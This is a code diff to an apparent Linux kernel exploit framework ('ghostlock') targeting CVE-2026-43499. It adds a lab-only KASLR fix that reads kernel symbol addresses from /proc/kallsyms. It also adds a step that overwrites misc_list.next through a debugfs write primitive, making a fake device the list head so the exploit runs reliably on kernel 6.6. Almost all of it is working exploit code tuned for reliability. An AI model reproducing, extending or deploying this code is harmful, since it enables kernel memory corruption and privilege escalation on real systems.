@@ -11,6 +11,8 @@
 
 #include "session/backend/cve_2026_43499_backend.hpp"
 
+#include <cstdio>
+#include <cstring>
 #include <thread>
 
 #include "attack/ops.hpp"
@@ -761,7 +763,46 @@ namespace ghostlock::session::backend {
                 stop_threads();
                 return StageResult::Failed;
             }
-            const uintptr_t text_base = link_base + slide;
+            uintptr_t text_base = link_base + slide;
+            /* Lab lever (2026-12-04): on this 6.6.66 image the perf vote lands
+             * one 2 MiB slot below _text on both sampled boots (voted base
+             * 0x...6200000 / 0x...0c00000 vs the true 0x...6400000 /
+             * 0x...0e00000: every profile symbol offset says so), so every
+             * profile text pointer is 2 MiB off and the first fops call traps
+             * KCFI (measured at vfs_write + f_op->write). With the lab root and
+             * kptr_restrict=0 the true base can be recovered from kallsyms:
+             * simple_attr_write's runtime address minus the profile's offset.
+             * Env-gated -- the product cannot read kallsyms. */
+            if (const char *v = getenv("GHOSTLOCK_LAB_SLIDE_FROM_KALLSYMS")) {
+                if (v[0] == '1' && umh.carrier.simple_attr_write.has_value() &&
+                    umh.carrier.simple_attr_write.value() != 0) {
+                    FILE *ksym = fopen("/proc/kallsyms", "re");
+                    if (ksym != nullptr) {
+                        char line[256];
+                        unsigned long long addr = 0;
+                        char type = 0;
+                        char name[160];
+                        while (fgets(line, sizeof(line), ksym) != nullptr) {
+                            if (sscanf(line, "%llx %c %159s", &addr, &type, name) == 3 &&
+                                strcmp(name, "simple_attr_write") == 0) {
+                                const uintptr_t cand =
+                                        static_cast<uintptr_t>(addr) -
+                                        static_cast<uintptr_t>(
+                                                umh.carrier.simple_attr_write.value());
+                                if (addr != 0 && (cand & 0x1fffffULL) == 0) {
+                                    pr_info("lab: kallsyms text_base=0x%zx "
+                                            "(slide base=0x%zx)\n",
+                                            static_cast<size_t>(cand),
+                                            static_cast<size_t>(text_base));
+                                    text_base = cand;
+                                }
+                                break;
+                            }
+                        }
+                        fclose(ksym);
+                    }
+                }
+            }
             const uintptr_t comm_off = profile::task_comm_off();
             uintptr_t path = 0;
             uintptr_t arg0 = 0;
@@ -1073,6 +1114,31 @@ namespace ghostlock::session::backend {
                 fd_c.reset(open(carrier_path, O_RDWR | O_NONBLOCK | O_CLOEXEC));
                 const int32_t open_c_errno = errno;
                 if (lab_trace) { pr_info("lab: carrier trace open c done errno=%d\n", open_c_errno); fflush(stdout); }
+                /* Promote D to the misc_list head through fd_c before opening
+                 * it. C.data was filled with the write target (misc_list.next),
+                 * so this single simple_attr_write -> debugfs_u64_set stores
+                 * &D.list at misc_list.next: C leaves the list and the D open
+                 * matches the head. This removes the carrier's dependency on
+                 * the insert walk preserving C.list.next, which 6.6's PI erase
+                 * does not (it relinks the inserted value with target-8) while
+                 * 5.10 does. No second route and no family-specific shape. */
+                if (fd_c.valid()) {
+                    const uintptr_t d_promote = page_base + support::kCarrierDOff;
+                    const uintptr_t d_list = d_promote + plan.miscdevice_list;
+                    if (!carrier_fd_write(fd_c.get(), d_list)) {
+                        pr_warning("umh stage: carrier promote failed errno=%d "
+                                   "(attempt %d/%d)\n", errno, attempt,
+                                   carrier_attempts);
+                        fd_c.reset();
+                        support::discard_prebuilt_page();
+                        continue;
+                    }
+                    if (lab_trace) {
+                        pr_info("lab: carrier trace promote misc_list.next=0x%zx\n",
+                                static_cast<size_t>(d_list));
+                        fflush(stdout);
+                    }
+                }
                 fd_d.reset(open(carrier_path2, O_RDWR | O_NONBLOCK | O_CLOEXEC));
                 const int32_t open_d_errno = errno;
                 if (lab_trace) { pr_info("lab: carrier trace open d done errno=%d\n", open_d_errno); fflush(stdout); }
